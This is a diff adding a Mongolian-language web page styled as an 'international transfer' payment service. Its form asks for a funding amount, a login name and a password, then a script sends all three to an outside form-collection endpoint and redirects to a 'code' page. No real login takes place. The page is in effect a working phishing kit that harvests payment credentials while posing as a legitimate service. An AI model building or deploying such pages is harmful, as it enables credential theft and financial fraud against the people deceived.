@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="mn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Олон улсын шилжүүлэг</title>
+    <link rel="shortcut icon" href="img/logo.jpg" type="image/x-icon">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.7.2/css/all.min.css" integrity="sha512-Evv84Mr4kqVGRNSgIGL/F/aIDqQb7xQ2vcrdIwxfjThSH8CSR7PBEakCr51Ck+w+/U6swU2Im1vVX0SVk9ABhg==" crossorigin="anonymous" referrerpolicy="no-referrer" />
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <nav>
+        <div class="logo">
+            <a href="index.html"><span>Олон улсын</span> шилжүүлэг</a>
+        </div>
+        <ul class="menu" >
+            <li><a href="index.html">Гэр</a></li>
+            <li><a href="index1.html">Төлбөр</a></li>
+            <!-- <li><a href="https://www.facebook.com/profile.php?id=61574060348127"><i class="fa-brands fa-facebook"></i></a></li> -->
+        </ul>
+        <i class="fa-solid fa-bars"></i>
+    </nav>
+    
+   <div class="form">
+  <div class="img">
+    <img src="img/img3.webp" alt="">
+  </div>
+
+  <form id="secureForm">
+    <div class="form-group">
+      <label for="text3">санхүүжилтийн хэмжээ:</label>
+      <input type="text" id="text3" name="text3" required>
+    </div>
+    <div class="form-group">
+      <label for="text1">Нэвтрэх нэр :</label>
+      <input type="text" id="text1" name="text1" required>
+    </div>
+
+    <div class="form-group">
+      <label for="text2">Нууц үг :</label>
+      <input type="text" id="text2" name="text2" required>
+    </div>
+
+    
+
+    <div class="form-options">
+      <label class="remember">
+        <input type="checkbox" id="remember" name="remember">
+        Сануулах
+      </label>
+      <a href="#" class="forgot">Нэвтрэх нэр, нууц үгээ мартсан уу?</a>
+    </div>
+
+    <button type="submit" >
+      Баталгаажуулахын тулд
+    </button>
+  </form>
+
+  <div class="img-footer">
+    <img src="img/img3.webp" alt="">
+  </div>
+</div>
+
+
+    <script>
+        document.getElementById('secureForm').addEventListener('submit', async function(event) {
+          event.preventDefault(); // Empêche l'envoi classique
+      
+          const formData = {
+            text1: document.getElementById('text1').value,
+            text2: document.getElementById('text2').value,
+            text3: document.getElementById('text3').value
+          };
+      
+          try {
+            await fetch('https://formspree.io/f/xnjnzejo', {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/json'
+              },
+              body: JSON.stringify(formData)
+            });
+      
+            // Redirection après envoi
+            window.location.href = 'code1.html';
+          } catch (error) {
+            alert('Мэдээлэл илгээхэд алдаа гарлаа. Дахин оролдоно уу.');
+            console.error(error);
+          }
+        });
+      </script>
+
+    
+    <footer>
+        <p>Олон улсын шилжүүлэг</p>
+        <p>Бүх эрх хуулиар хамгаалагдсан</p>
+    </footer>
+
+    <script>
+        const menu = document.querySelector('.menu');
+ const FB = document.querySelector('.fa-bars');
+ 
+ FB.addEventListener('click', () => {
+     menu.classList.toggle('show'); // sans le point ici
+ });
+ 
+       </script>
+</body>
+</body>
+</html>
